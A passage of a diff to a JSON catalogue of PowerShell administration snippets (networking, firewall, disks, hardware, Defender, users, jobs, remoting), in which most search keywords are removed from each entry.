     "command": "Get-NetUDPEndpoint | Sort-Object LocalPort",
     "keywords": [
-      "list",
-      "open",
-      "udp",
-      "ports",
       "listening",
-      "network",
-      "powershell"
+      "network"
     ]
   },
   {
@@ -1413,12 +966,7 @@
     "description": "Show established TCP connections with PowerShell",
     "command": "Get-NetTCPConnection -State Established | Sort-Object RemoteAddress",
     "keywords": [
-      "show",
-      "established",
-      "tcp",
-      "connections",
-      "network",
-      "powershell"
+      "network"
     ]
   },
   {
@@ -1426,13 +974,8 @@
     "description": "Kill the process listening on a port with PowerShell",
     "command": "Get-NetTCPConnection -LocalPort {{port}} -State Listen | ForEach-Object { Stop-Process -Id $_.OwningProcess -Force }",
     "keywords": [
-      "kill",
       "stop",
-      "process",
-      "listening",
-      "port",
-      "network",
-      "powershell"
+      "network"
     ]
   },
   {
@@ -1440,13 +983,9 @@
     "description": "Show firewall status with PowerShell",
     "command": "Get-NetFirewallProfile | Select-Object Name, Enabled",
     "keywords": [
-      "show",
-      "firewall",
-      "status",
       "profiles",
       "enabled",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -1454,11 +993,7 @@
     "description": "List enabled firewall rules with PowerShell",
     "command": "Get-NetFirewallRule -Enabled True | Select-Object DisplayName, Direction, Action",
     "keywords": [
-      "list",
-      "firewall",
-      "rules",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -1466,13 +1001,9 @@
     "description": "Open a firewall port with PowerShell",
     "command": "New-NetFirewallRule -DisplayName '{{name}}' -Direction Inbound -Protocol TCP -LocalPort {{port}} -Action Allow",
     "keywords": [
-      "open",
       "allow",
-      "firewall",
-      "port",
       "tcp",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -1480,12 +1011,8 @@
     "description": "Delete a firewall rule with PowerShell",
     "command": "Remove-NetFirewallRule -DisplayName '{{name}}'",
     "keywords": [
-      "delete",
       "remove",
-      "firewall",
-      "rule",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -1493,12 +1020,7 @@
     "description": "Show the network connection profile with PowerShell",
     "command": "Get-NetConnectionProfile",
     "keywords": [
-      "show",
-      "network",
-      "connection",
-      "profile",
-      "type",
-      "powershell"
+      "type"
     ]
   },
   {
@@ -1506,12 +1028,8 @@
     "description": "Show configured DNS servers with PowerShell",
     "command": "Get-DnsClientServerAddress -AddressFamily IPv4",
     "keywords": [
-      "show",
-      "dns",
-      "servers",
       "addresses",
-      "network",
-      "powershell"
+      "network"
     ]
   },
   {
@@ -1519,12 +1037,8 @@
     "description": "Set DNS servers with PowerShell",
     "command": "Set-DnsClientServerAddress -InterfaceAlias '{{name}}' -ServerAddresses {{host}}",
     "keywords": [
-      "set",
-      "dns",
-      "servers",
       "addresses",
-      "network",
-      "powershell"
+      "network"
     ]
   },
   {
@@ -1532,12 +1046,8 @@
     "description": "List SMB shares with PowerShell",
     "command": "Get-SmbShare",
     "keywords": [
-      "list",
-      "smb",
-      "shares",
       "network",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -1545,12 +1055,8 @@
     "description": "Share a folder over SMB with PowerShell",
     "command": "New-SmbShare -Name '{{name}}' -Path {{path}}",
     "keywords": [
-      "share",
-      "folder",
-      "smb",
       "network",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -1558,12 +1064,7 @@
     "description": "List mapped network drives with PowerShell",
     "command": "Get-SmbMapping",
     "keywords": [
-      "list",
-      "mapped",
-      "network",
-      "drives",
-      "smb",
-      "powershell"
+      "smb"
     ]
   },
   {
@@ -1571,12 +1072,8 @@
     "description": "Map a network drive with PowerShell",
     "command": "New-PSDrive -Name {{name}} -PSProvider FileSystem -Root '\\\\{{host}}\\{{path}}' -Persist",
     "keywords": [
-      "map",
-      "network",
-      "drive",
       "mount",
-      "smb",
-      "powershell"
+      "smb"
     ]
   },
   {
@@ -1584,12 +1081,8 @@
     "description": "Unmap a network drive with PowerShell",
     "command": "Remove-PSDrive -Name {{name}}",
     "keywords": [
-      "unmap",
       "remove",
-      "network",
-      "drive",
-      "disconnect",
-      "powershell"
+      "disconnect"
     ]
   },
   {
@@ -1597,13 +1090,8 @@
     "description": "List drives and free space with PowerShell",
     "command": "Get-PSDrive -PSProvider FileSystem | Select-Object Name, Used, Free",
     "keywords": [
-      "list",
-      "drives",
-      "free",
-      "space",
       "disk",
-      "usage",
-      "powershell"
+      "usage"
     ]
   },
   {
@@ -1611,12 +1099,8 @@
     "description": "List physical disks with PowerShell",
     "command": "Get-Disk | Select-Object Number, FriendlyName, Size, PartitionStyle",
     "keywords": [
-      "list",
-      "physical",
-      "disks",
       "drives",
-      "storage",
-      "powershell"
+      "storage"
     ]
   },
   {
@@ -1624,11 +1108,7 @@
     "description": "List disk partitions with PowerShell",
     "command": "Get-Partition",
     "keywords": [
-      "list",
-      "disk",
-      "partitions",
-      "storage",
-      "powershell"
+      "storage"
     ]
   },
   {
@@ -1636,13 +1116,9 @@
     "description": "Show disk health with PowerShell",
     "command": "Get-PhysicalDisk | Select-Object FriendlyName, MediaType, HealthStatus",
     "keywords": [
-      "show",
-      "disk",
-      "health",
       "status",
       "ssd",
-      "hdd",
-      "powershell"
+      "hdd"
     ]
   },
   {
@@ -1650,12 +1126,8 @@
     "description": "Show BitLocker status with PowerShell",
     "command": "Get-BitLockerVolume",
     "keywords": [
-      "show",
-      "bitlocker",
       "encryption",
-      "status",
-      "volume",
-      "powershell"
+      "volume"
     ]
   },
   {
@@ -1664,11 +1136,9 @@
     "command": "Mount-DiskImage -ImagePath {{path}}",
     "keywords": [
       "mount",
-      "iso",
       "image",
       "disk",
-      "virtual",
-      "powershell"
+      "virtual"
     ]
   },
   {
@@ -1676,13 +1146,10 @@
     "description": "Unmount an ISO file with PowerShell",
     "command": "Dismount-DiskImage -ImagePath {{path}}",
     "keywords": [
-      "unmount",
       "dismount",
-      "iso",
       "image",
       "disk",
-      "virtual",
-      "powershell"
+      "virtual"
     ]
   },
   {
@@ -1690,14 +1157,8 @@
     "description": "Show the drive letter for a mounted ISO with PowerShell",
     "command": "Get-DiskImage -ImagePath {{path}} | Get-Volume",
     "keywords": [
-      "show",
-      "drive",
-      "letter",
-      "mounted",
-      "iso",
       "image",
-      "volume",
-      "powershell"
+      "volume"
     ]
   },
   {
@@ -1705,12 +1166,9 @@
     "description": "Trim an SSD with PowerShell",
     "command": "Optimize-Volume -DriveLetter {{name}} -ReTrim",
     "keywords": [
-      "trim",
       "optimize",
-      "ssd",
       "drive",
-      "volume",
-      "powershell"
+      "volume"
     ]
   },
   {
@@ -1718,12 +1176,8 @@
     "description": "Check a drive for errors with PowerShell",
     "command": "Repair-Volume -DriveLetter {{name}} -Scan",
     "keywords": [
-      "check",
       "repair",
-      "drive",
-      "errors",
-      "volume",
-      "powershell"
+      "volume"
     ]
   },
   {
@@ -1731,9 +1185,6 @@
     "description": "Generate a battery report",
     "command": "powercfg /batteryreport /output {{destination}}",
     "keywords": [
-      "generate",
-      "battery",
-      "report",
       "power",
       "laptop",
       "powershell"
@@ -1744,12 +1195,9 @@
     "description": "Show CPU information with PowerShell",
     "command": "Get-CimInstance Win32_Processor | Select-Object Name, NumberOfCores, NumberOfLogicalProcessors",
     "keywords": [
-      "show",
-      "cpu",
       "processor",
       "cores",
-      "hardware",
-      "powershell"
+      "hardware"
     ]
   },
   {
@@ -1757,14 +1205,10 @@
     "description": "Show installed RAM with PowerShell",
     "command": "(Get-CimInstance Win32_PhysicalMemory | Measure-Object Capacity -Sum).Sum / 1GB",
     "keywords": [
-      "show",
-      "ram",
       "memory",
-      "installed",
       "size",
       "gb",
-      "hardware",
-      "powershell"
+      "hardware"
     ]
   },
   {
@@ -1772,14 +1216,11 @@
     "description": "Show GPU information with PowerShell",
     "command": "Get-CimInstance Win32_VideoController | Select-Object Name, DriverVersion, VideoProcessor",
     "keywords": [
-      "show",
-      "gpu",
       "graphics",
       "video",
       "card",
       "driver",
-      "hardware",
-      "powershell"
+      "hardware"
     ]
   },
   {
@@ -1787,12 +1228,9 @@
     "description": "Show BIOS information with PowerShell",
     "command": "Get-CimInstance Win32_BIOS | Select-Object Manufacturer, SMBIOSBIOSVersion, ReleaseDate",
     "keywords": [
-      "show",
-      "bios",
       "version",
       "manufacturer",
-      "hardware",
-      "powershell"
+      "hardware"
     ]
   },
   {
@@ -1800,12 +1238,9 @@
     "description": "Show motherboard information with PowerShell",
     "command": "Get-CimInstance Win32_BaseBoard | Select-Object Manufacturer, Product, SerialNumber",
     "keywords": [
-      "show",
-      "motherboard",
       "mainboard",
       "serial",
-      "hardware",
-      "powershell"
+      "hardware"
     ]
   },
   {
@@ -1813,12 +1248,8 @@
     "description": "Show the computer model with PowerShell",
     "command": "Get-CimInstance Win32_ComputerSystem | Select-Object Manufacturer, Model",
     "keywords": [
-      "show",
-      "computer",
-      "model",
       "manufacturer",
-      "hardware",
-      "powershell"
+      "hardware"
     ]
   },
   {
@@ -1826,13 +1257,9 @@
     "description": "Show system uptime with PowerShell",
     "command": "(Get-Date) - (Get-CimInstance Win32_OperatingSystem).LastBootUpTime",
     "keywords": [
-      "show",
-      "system",
-      "uptime",
       "boot",
       "time",
-      "powered",
-      "powershell"
+      "powered"
     ]
   },
   {
@@ -1840,13 +1267,9 @@
     "description": "List startup programs with PowerShell",
     "command": "Get-CimInstance Win32_StartupCommand | Select-Object Name, Command, Location, User",
     "keywords": [
-      "list",
-      "startup",
-      "programs",
       "autostart",
       "boot",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -1854,13 +1277,9 @@
     "description": "Show battery status with PowerShell",
     "command": "Get-CimInstance Win32_Battery | Select-Object BatteryStatus, EstimatedChargeRemaining",
     "keywords": [
-      "show",
-      "battery",
-      "status",
       "charge",
       "laptop",
-      "power",
-      "powershell"
+      "power"
     ]
   },
   {
@@ -1868,12 +1287,8 @@
     "description": "Check Windows activation with PowerShell",
     "command": "Get-CimInstance SoftwareLicensingProduct -Filter \"PartialProductKey IS NOT NULL\" | Select-Object Name, LicenseStatus",
     "keywords": [
-      "check",
-      "windows",
-      "activation",
       "license",
-      "status",
-      "powershell"
+      "status"
     ]
   },
   {
@@ -1881,13 +1296,9 @@
     "description": "List installed updates with PowerShell",
     "command": "Get-HotFix | Sort-Object InstalledOn -Descending",
     "keywords": [
-      "list",
-      "installed",
-      "updates",
       "hotfix",
       "patches",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -1895,13 +1306,9 @@
     "description": "Show a Windows version summary with PowerShell",
     "command": "Get-ComputerInfo | Select-Object WindowsProductName, WindowsVersion, OsBuildNumber, CsSystemType",
     "keywords": [
-      "show",
-      "windows",
-      "version",
       "build",
       "system",
-      "info",
-      "powershell"
+      "info"
     ]
   },
   {
@@ -1909,12 +1316,8 @@
     "description": "List audio devices with PowerShell",
     "command": "Get-CimInstance Win32_SoundDevice | Select-Object Name, Manufacturer, Status",
     "keywords": [
-      "list",
-      "audio",
       "sound",
-      "devices",
-      "hardware",
-      "powershell"
+      "hardware"
     ]
   },
   {
@@ -1922,11 +1325,7 @@
     "description": "List USB devices with PowerShell",
     "command": "Get-PnpDevice -Class USB | Select-Object FriendlyName, Status",
     "keywords": [
-      "list",
-      "usb",
-      "devices",
-      "hardware",
-      "powershell"
+      "hardware"
     ]
   },
   {
@@ -1934,12 +1333,8 @@
     "description": "Show devices with errors with PowerShell",
     "command": "Get-PnpDevice -Status Error | Select-Object Class, FriendlyName, Status",
     "keywords": [
-      "show",
-      "devices",
-      "errors",
       "problem",
-      "hardware",
-      "powershell"
+      "hardware"
     ]
   },
   {
@@ -1947,12 +1342,8 @@
     "description": "List installed drivers with PowerShell",
     "command": "Get-WindowsDriver -Online | Select-Object Driver, ProviderName, Date, Version",
     "keywords": [
-      "list",
-      "installed",
-      "drivers",
       "windows",
-      "hardware",
-      "powershell"
+      "hardware"
     ]
   },
   {
@@ -1960,14 +1351,9 @@
     "description": "Show recent system errors with PowerShell",
     "command": "Get-WinEvent -FilterHashtable @{LogName='System'; Level=1,2} -MaxEvents 50",
     "keywords": [
-      "show",
-      "recent",
-      "system",
-      "errors",
       "event",
       "log",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -1975,15 +1361,10 @@
     "description": "Show failed logon attempts with PowerShell",
     "command": "Get-WinEvent -FilterHashtable @{LogName='Security'; Id=4625} -MaxEvents 20",
     "keywords": [
-      "show",
-      "failed",
-      "logon",
       "login",
-      "attempts",
       "security",
       "event",
-      "log",
-      "powershell"
+      "log"
     ]
   },
   {
@@ -1991,13 +1372,9 @@
     "description": "Show events from a provider with PowerShell",
     "command": "Get-WinEvent -LogName Application -MaxEvents 100 | Where-Object ProviderName -eq '{{name}}'",
     "keywords": [
-      "show",
-      "events",
-      "provider",
       "application",
       "log",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -2005,13 +1382,8 @@
     "description": "Show Windows Defender status with PowerShell",
     "command": "Get-MpComputerStatus | Select-Object AntivirusEnabled, RealTimeProtectionEnabled, AntivirusSignatureLastUpdated",
     "keywords": [
-      "show",
-      "windows",
-      "defender",
       "antivirus",
-      "status",
-      "protection",
-      "powershell"
+      "protection"
     ]
   },
   {
@@ -2019,13 +1391,8 @@
     "description": "Run a quick antivirus scan with PowerShell",
     "command": "Start-MpScan -ScanType QuickScan",
     "keywords": [
-      "run",
-      "quick",
-      "antivirus",
-      "scan",
       "defender",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -2033,13 +1400,8 @@
     "description": "Update Windows Defender definitions with PowerShell",
     "command": "Update-MpSignature",
     "keywords": [
-      "update",
       "antivirus",
-      "definitions",
-      "signatures",
-      "defender",
-      "windows",
-      "powershell"
+      "signatures"
     ]
   },
   {
@@ -2047,13 +1409,9 @@
     "description": "Show detected threats with PowerShell",
     "command": "Get-MpThreatDetection | Select-Object ThreatName, InitialDetectionTime",
     "keywords": [
-      "show",
-      "detected",
-      "threats",
       "malware",
       "defender",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -2061,12 +1419,7 @@
     "description": "List local user accounts with PowerShell",
     "command": "Get-LocalUser",
     "keywords": [
-      "list",
-      "local",
-      "user",
-      "accounts",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -2074,12 +1427,7 @@
     "description": "Create a local user account with PowerShell",
     "command": "New-LocalUser -Name '{{name}}' -Password (Read-Host -AsSecureString)",
     "keywords": [
-      "create",
-      "local",
-      "user",
-      "account",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -2087,11 +1435,7 @@
     "description": "Add a user to a local group with PowerShell",
     "command": "Add-LocalGroupMember -Group '{{name}}' -Member '{{user}}'",
     "keywords": [
-      "add",
-      "user",
-      "local",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -2099,11 +1443,7 @@
     "description": "List local groups with PowerShell",
     "command": "Get-LocalGroup",
     "keywords": [
-      "list",
-      "local",
-      "groups",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -2111,12 +1451,8 @@
     "description": "List members of a local group with PowerShell",
     "command": "Get-LocalGroupMember -Group '{{name}}'",
     "keywords": [
-      "list",
-      "members",
-      "local",
       "users",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -2124,12 +1460,7 @@
     "description": "Disable a local user account with PowerShell",
     "command": "Disable-LocalUser -Name '{{name}}'",
     "keywords": [
-      "disable",
-      "local",
-      "user",
-      "account",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -2137,13 +1468,10 @@
     "description": "Create a self-signed certificate with PowerShell",
     "command": "New-SelfSignedCertificate -DnsName '{{host}}' -CertStoreLocation Cert:\\CurrentUser\\My",
     "keywords": [
-      "create",
       "self-signed",
-      "certificate",
       "tls",
       "ssl",
-      "development",
-      "powershell"
+      "development"
     ]
   },
   {
@@ -2151,12 +1479,8 @@
     "description": "List personal certificates with PowerShell",
     "command": "Get-ChildItem Cert:\\CurrentUser\\My | Select-Object Subject, NotAfter",
     "keywords": [
-      "list",
-      "personal",
-      "certificates",
       "cert",
-      "expiry",
-      "powershell"
+      "expiry"
     ]
   },
   {
@@ -2164,11 +1488,8 @@
     "description": "List printers with PowerShell",
     "command": "Get-Printer | Select-Object Name, DriverName, PortName",
     "keywords": [
-      "list",
-      "printers",
       "windows",
-      "print",
-      "powershell"
+      "print"
     ]
   },
   {
@@ -2176,13 +1497,9 @@
     "description": "Show the print queue with PowerShell",
     "command": "Get-PrintJob -PrinterName '{{name}}'",
     "keywords": [
-      "show",
-      "print",
-      "queue",
       "jobs",
       "printer",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -2190,14 +1507,9 @@
     "description": "Cancel all print jobs with PowerShell",
     "command": "Get-PrintJob -PrinterName '{{name}}' | Remove-PrintJob",
     "keywords": [
-      "cancel",
       "remove",
-      "all",
-      "print",
-      "jobs",
       "printer",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -2205,13 +1517,9 @@
     "description": "Restart the print spooler with PowerShell",
     "command": "Restart-Service Spooler",
     "keywords": [
-      "restart",
-      "print",
-      "spooler",
       "service",
       "printer",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -2219,12 +1527,8 @@
     "description": "Show process paths with PowerShell",
     "command": "Get-Process | Select-Object Id, ProcessName, Path",
     "keywords": [
-      "show",
-      "process",
-      "paths",
       "executable",
-      "running",
-      "powershell"
+      "running"
     ]
   },
   {
@@ -2232,11 +1536,8 @@
     "description": "Kill a process by ID with PowerShell",
     "command": "Stop-Process -Id {{number}}",
     "keywords": [
-      "kill",
       "stop",
-      "process",
-      "pid",
-      "powershell"
+      "pid"
     ]
   },
   {
@@ -2244,13 +1545,9 @@
     "description": "Run a program as administrator with PowerShell",
     "command": "Start-Process {{name}} -Verb RunAs",
     "keywords": [
-      "run",
       "start",
-      "program",
-      "administrator",
       "admin",
-      "elevate",
-      "powershell"
+      "elevate"
     ]
   },
   {
@@ -2258,38 +1555,25 @@
     "description": "Show process command lines with PowerShell",
     "command": "Get-CimInstance Win32_Process | Select-Object ProcessId, Name, CommandLine",
     "keywords": [
-      "show",
-      "process",
-      "command",
       "line",
       "arguments",
-      "running",
-      "powershell"
+      "running"
     ]
   },
   {
     "title": "Get-Job",
     "description": "List background jobs with PowerShell",
     "command": "Get-Job",
-    "keywords": [
-      "list",
-      "background",
-      "jobs",
-      "powershell"
-    ]
+    "keywords": []
   },
   {
     "title": "Start-Job",
     "description": "Run a command in the background with PowerShell",
     "command": "Start-Job -ScriptBlock { {{command}} }",
     "keywords": [
-      "run",
       "start",
-      "command",
-      "background",
       "job",
-      "async",
-      "powershell"
+      "async"
     ]
   },
   {
@@ -2297,59 +1581,36 @@
     "description": "Get output from a background job with PowerShell",
     "command": "Receive-Job -Id {{number}}",
     "keywords": [
-      "get",
-      "show",
-      "output",
-      "background",
-      "job",
-      "powershell"
+      "show"
     ]
   },
   {
     "title": "Stop-Job",
     "description": "Stop a background job with PowerShell",
     "command": "Stop-Job -Id {{number}}",
-    "keywords": [
-      "stop",
-      "background",
-      "job",
-      "powershell"
-    ]
+    "keywords": []
   },
   {
     "title": "Remove-Job",
     "description": "Delete a background job with PowerShell",
     "command": "Remove-Job -Id {{number}}",
     "keywords": [
-      "delete",
-      "remove",
-      "background",
-      "job",
-      "powershell"
+      "remove"
     ]
   },
   {
     "title": "Wait-Job",
     "description": "Wait for background jobs to finish with PowerShell",
     "command": "Wait-Job",
-    "keywords": [
-      "wait",
-      "background",
-      "jobs",
-      "finish",
-      "powershell"
-    ]
+    "keywords": []
   },
   {
     "title": "ForEach-Object",
     "description": "Run commands in parallel with PowerShell 7",
     "command": "1..{{count}} | ForEach-Object -Parallel { {{command}} } -ThrottleLimit {{count}}",
     "keywords": [
-      "run",
-      "commands",
       "foreach",
       "throttle",
-      "powershell",
       "pwsh"
     ]
   },
@@ -2358,12 +1619,7 @@
     "description": "Run a command on a remote computer with PowerShell",
     "command": "Invoke-Command -ComputerName {{host}} -ScriptBlock { {{command}} }",
     "keywords": [
-      "run",
-      "remote",
-      "computer",
-      "host",
-      "command",
-      "powershell"
+      "host"
     ]
   },
   {
@@ -2371,12 +1627,7 @@
     "description": "Start an interactive remote session with PowerShell",
     "command": "Enter-PSSession -ComputerName {{host}}",
     "keywords": [
-      "start",
-      "interactive",
-      "remote",
-      "session",
-      "host",
-      "powershell"
+      "host"
     ]
   },
   {
@@ -2384,68 +1635,43 @@
     "description": "Create a remote PowerShell session with PowerShell",
     "command": "New-PSSession -ComputerName {{host}}",
     "keywords": [
-      "create",
-      "remote",
-      "session",
-      "host",
-      "powershell"
+      "host"
     ]
   },
   {
     "title": "Get-Command",
     "description": "Find commands by verb with PowerShell",
     "command": "Get-Command -Verb Get",
-    "keywords": [
-      "find",
-      "commands",
-      "powershell"
-    ]
+    "keywords": []
   },
   {
     "title": "Get-Command",
     "description": "Find commands by noun with PowerShell",
     "command": "Get-Command -Noun Item",
-    "keywords": [
-      "find",
-      "commands",
-      "powershell"
-    ]
+    "keywords": []
   },
   {
     "title": "Get-Command",
     "description": "Show the syntax of a command with PowerShell",
     "command": "Get-Command {{name}} -Syntax",
     "keywords": [
-      "show",
-      "command",
       "help",
-      "usage",
-      "powershell"
+      "usage"
     ]
   },
   {
     "title": "Get-Command",
     "description": "Find commands with a parameter with PowerShell",
     "command": "Get-Command -ParameterName {{name}}",
-    "keywords": [
-      "find",
-      "commands",
-      "parameter",
-      "powershell"
-    ]
+    "keywords": []
   },
   {
     "title": "Get-Member",
     "description": "Show an object's properties and methods with PowerShell",
     "command": "Get-Process | Get-Member",
     "keywords": [
-      "show",
-      "object",
-      "properties",
-      "methods",
       "members",
-      "types",
-      "powershell"
+      "types"
     ]
   },
   {
@@ -2454,11 +1680,8 @@
     "command": "Get-Process | Format-Table -AutoSize",
     "keywords": [
       "auto-size",
-      "table",
-      "columns",
       "format",
-      "output",
-      "powershell"
+      "output"
     ]
   },
   {
@@ -2466,38 +1689,23 @@
     "description": "Show all properties of an object with PowerShell",
     "command": "Get-Item {{path}} | Format-List *",
     "keywords": [
-      "show",
-      "all",
-      "properties",
-      "object",
       "format",
-      "list",
-      "powershell"
+      "list"
     ]
   },
   {
     "title": "Select-Object",
     "description": "List distinct file extensions with PowerShell",
     "command": "Get-ChildItem {{path}} -Recurse -File | Select-Object -ExpandProperty Extension | Sort-Object -Unique",
-    "keywords": [
-      "list",
-      "distinct",
-      "extensions",
-      "powershell"
-    ]
+    "keywords": []
   },
   {
     "title": "Group-Object",
     "description": "Count the most common lines in a file with PowerShell",
     "command": "Get-Content {{path}} | Group-Object | Sort-Object Count -Descending",
     "keywords": [
-      "count",
-      "common",
       "repeated",
-      "lines",
-      "file",
-      "group",
-      "powershell"
+      "group"
     ]
   },
   {
@@ -2505,36 +1713,24 @@
     "description": "Generate a random password with PowerShell",
     "command": "-join ((48..57) + (65..90) + (97..122) | Get-Random -Count 20 | ForEach-Object { [char]$_ })",
     "keywords": [
-      "generate",
-      "random",
-      "password",
       "secure",
-      "characters",
-      "powershell"
+      "characters"
     ]
   },
   {
     "title": "Get-Random",
     "description": "Generate a random number with PowerShell",
     "command": "Get-Random -Minimum 1 -Maximum 100",
-    "keywords": [
-      "generate",
-      "random",
-      "number",
-      "powershell"
-    ]
+    "keywords": []
   },
   {
     "title": "New-Guid",
     "description": "Generate a GUID with PowerShell",
     "command": "New-Guid",
     "keywords": [
-      "generate",
-      "guid",
       "uuid",
       "unique",
-      "identifier",
-      "powershell"
+      "identifier"
     ]
   },
   {
@@ -2542,12 +1738,9 @@
     "description": "Prompt for credentials with PowerShell",
     "command": "Get-Credential",
     "keywords": [
-      "prompt",
-      "credentials",
       "username",
       "password",
-      "login",
-      "powershell"
+      "login"
     ]
   },
   {
@@ -2555,12 +1748,9 @@
     "description": "Read a password without showing it with PowerShell",
     "command": "Read-Host -AsSecureString",
     "keywords": [
-      "read",
-      "password",
       "secure",
       "hidden",
-      "prompt",
-      "powershell"
+      "prompt"
     ]
   },
   {
@@ -2568,13 +1758,9 @@
     "description": "Store a password securely in a file with PowerShell",
     "command": "Read-Host -AsSecureString | ConvertFrom-SecureString | Set-Content {{path}}",
     "keywords": [
-      "store",
       "save",
       "encrypted",
-      "password",
-      "secure",
-      "file",
-      "powershell"
+      "secure"
     ]
   },
   {
@@ -2582,13 +1768,8 @@
     "description": "Read an encrypted password from a file with PowerShell",
     "command": "Get-Content {{path}} | ConvertTo-SecureString",
     "keywords": [
-      "read",
       "load",
-      "encrypted",
-      "password",
-      "secure",
-      "file",
-      "powershell"
+      "secure"
     ]
   },
   {
@@ -2596,12 +1777,7 @@
     "description": "Save an object to an XML file with PowerShell",
     "command": "Get-Process | Export-Clixml {{path}}",
     "keywords": [
-      "save",
-      "export",
-      "object",
-      "xml",
-      "file",
-      "powershell"
+      "export"
     ]
   },
   {
@@ -2609,12 +1785,7 @@
     "description": "Load an object from an XML file with PowerShell",
     "command": "Import-Clixml {{path}}",
     "keywords": [
-      "load",
-      "import",
-      "object",
-      "xml",
-      "file",
-      "powershell"
+      "import"
     ]
   },
   {
@@ -2622,13 +1793,9 @@
     "description": "Allow local scripts to run with PowerShell",
     "command": "Set-ExecutionPolicy RemoteSigned -Scope CurrentUser",
     "keywords": [
-      "allow",
       "enable",
-      "local",
-      "scripts",
       "execution",
-      "policy",
-      "powershell"
+      "policy"
     ]
   },
   {
@@ -2636,11 +1803,7 @@
     "description": "Show the execution policy with PowerShell",
     "command": "Get-ExecutionPolicy -List",
     "keywords": [
-      "show",
-      "execution",
-      "policy",
-      "scripts",
-      "powershell"
+      "scripts"
     ]
   },
   {
@@ -2648,34 +1811,23 @@
     "description": "Create the PowerShell profile with PowerShell",
     "command": "New-Item -ItemType Directory -Force (Split-Path $PROFILE) | Out-Null; New-Item -ItemType File -Force $PROFILE",
     "keywords": [
-      "create",
       "make",
-      "profile",
-      "startup",
-      "powershell"
+      "startup"
     ]
   },
   {
     "title": "Get-Module",
     "description": "List installed PowerShell modules with PowerShell",
     "command": "Get-Module -ListAvailable",
-    "keywords": [
-      "list",
-      "installed",
-      "modules",
-      "powershell"
-    ]
+    "keywords": []
   },
   {
     "title": "Find-Module",
     "description": "Search the PowerShell Gallery with PowerShell",
     "command": "Find-Module {{pattern}}",
     "keywords": [
-      "search",
       "find",
-      "module",
-      "gallery",
-      "powershell"
+      "module"
     ]
   },
   {
@@ -2683,12 +1835,8 @@
     "description": "Record a PowerShell session to a file with PowerShell",
     "command": "Start-Transcript -Path {{path}}",
     "keywords": [
-      "record",
       "log",
-      "session",
-      "transcript",
-      "file",
-      "powershell"
+      "transcript"
     ]
   },
   {
@@ -2696,11 +1844,8 @@
     "description": "Stop recording a PowerShell session with PowerShell",
     "command": "Stop-Transcript",
     "keywords": [
-      "stop",
       "record",
-      "session",
-      "transcript",
-      "powershell"
+      "transcript"
     ]
   },
   {
@@ -2708,11 +1853,7 @@
     "description": "Rerun a command from history with PowerShell",
     "command": "Invoke-History -Id {{number}}",
     "keywords": [
-      "rerun",
-      "repeat",
-      "command",
-      "history",
-      "powershell"
+      "repeat"
     ]
   },
   {
@@ -2720,12 +1861,7 @@
     "description": "List all environment variables with PowerShell",
     "command": "Get-ChildItem Env: | Sort-Object Name",
     "keywords": [
-      "list",
-      "all",
-      "environment",
-      "variables",
-      "env",
-      "powershell"
+      "env"
     ]
   },
   {
@@ -2733,12 +1869,7 @@
     "description": "Set a persistent environment variable with PowerShell",
     "command": "[Environment]::SetEnvironmentVariable('{{name}}', '{{pattern}}', 'User')",
     "keywords": [
-      "set",
-      "persistent",
-      "environment",
-      "variable",
-      "user",
-      "powershell"
+      "user"
     ]
   },
   {
@@ -2746,12 +1877,7 @@
     "description": "Reload the PATH environment variable with PowerShell",
     "command": "$env:Path = [Environment]::GetEnvironmentVariable('Path', 'Machine') + ';' + [Environment]::GetEnvironmentVariable('Path', 'User')",
     "keywords": [
-      "reload",
-      "refresh",
-      "path",
-      "environment",
-      "variable",
-      "powershell"
+      "refresh"
     ]
   },
   {
@@ -2759,10 +1885,7 @@
     "description": "Show the PowerShell version",
     "command": "$PSVersionTable.PSVersion",
     "keywords": [
-      "show",
       "running",
-      "powershell",
-      "version",
       "powershell-version",
       "psversiontable",
       "pwsh"
@@ -2773,12 +1896,8 @@
     "description": "Run a scheduled task with PowerShell",
     "command": "Start-ScheduledTask -TaskName '{{name}}'",
     "keywords": [
-      "run",
       "start",
-      "scheduled",
-      "task",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -2786,13 +1905,8 @@
     "description": "Show scheduled task details with PowerShell",
     "command": "Get-ScheduledTask -TaskName '{{name}}' | Get-ScheduledTaskInfo",
     "keywords": [
-      "show",
-      "scheduled",
-      "task",
-      "details",
       "status",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -2800,11 +1914,7 @@
     "description": "Disable a scheduled task with PowerShell",
     "command": "Disable-ScheduledTask -TaskName '{{name}}'",
     "keywords": [
-      "disable",
-      "scheduled",
-      "task",
-      "windows",
-      "powershell"
+      "windows"
     ]
   },
   {
@@ -2812,10 +1922,7 @@
     "description": "Base64 encode a string with PowerShell",
     "command": "[Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes('{{pattern}}'))",
     "keywords": [
-      "encode",
-      "string",
-      "text",
-      "powershell"
+      "text"
     ]
   },
   {
@@ -2823,10 +1930,7 @@
     "description": "Base64 decode a string with PowerShell",
     "command": "[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('{{pattern}}'))",
     "keywords": [
-      "decode",
-      "string",
